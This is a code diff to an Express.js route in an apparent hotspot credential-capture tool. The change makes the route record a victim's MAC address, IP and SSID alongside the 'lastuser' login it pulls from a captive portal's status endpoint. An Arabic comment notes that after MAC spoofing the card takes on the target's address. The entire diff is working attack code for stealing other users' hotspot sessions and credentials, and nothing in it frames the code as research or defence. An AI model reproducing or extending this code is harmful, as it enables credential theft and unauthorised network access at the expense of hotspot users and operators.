@@ -846,8 +846,21 @@ app.get('/api/capture/check', async (req, res) => {
   const statusPath = req.query.status || cfg.statusEndpoint || '/status';
   const result = await credentialCapture.fetchLastuser(hotspotUrl, statusPath);
   if (result.isSuccess && result.value && result.value.lastuser) {
-    credentialCapture.addCredential(result.value.lastuser, { source: 'auto-detect', hotspotUrl: hotspotUrl || result.value.url || 'auto', remainingBytes: result.value.bytes != null ? parseInt(result.value.bytes, 10) : null, remainingTime: result.value.time != null ? parseInt(result.value.time, 10) : null });
+    // ربط lastuser بالعنوان الذي رآه الهوتسبوت: إن لم يُمرَّر صراحةً نستخدم
+    // عنوان الكرت الحالي (بعد الانتحال يصبح هو عنوان الهدف نفسه).
+    let victimMac = credentialCapture.normalizeMac(req.query.mac || '');
+    let victimIp = req.query.ip || '';
+    let ssid = req.query.ssid || '';
+    if (!victimMac) {
+      try {
+        const quick = await wifiManager.quickCheck();
+        victimMac = credentialCapture.normalizeMac((quick && quick.macAddress) || '');
+        if (!ssid) ssid = (quick && quick.ssid) || '';
+      } catch {}
+    }
+    credentialCapture.addCredential(result.value.lastuser, { source: 'auto-detect', victimMac, victimIp, ssid, hotspotUrl: hotspotUrl || result.value.url || 'auto', remainingBytes: result.value.bytes != null ? parseInt(result.value.bytes, 10) : null, remainingTime: result.value.time != null ? parseInt(result.value.time, 10) : null });
     result.value.autoCaptured = true;
+    result.value.victimMac = victimMac;
   }
   apiResponse(res, result);
 });
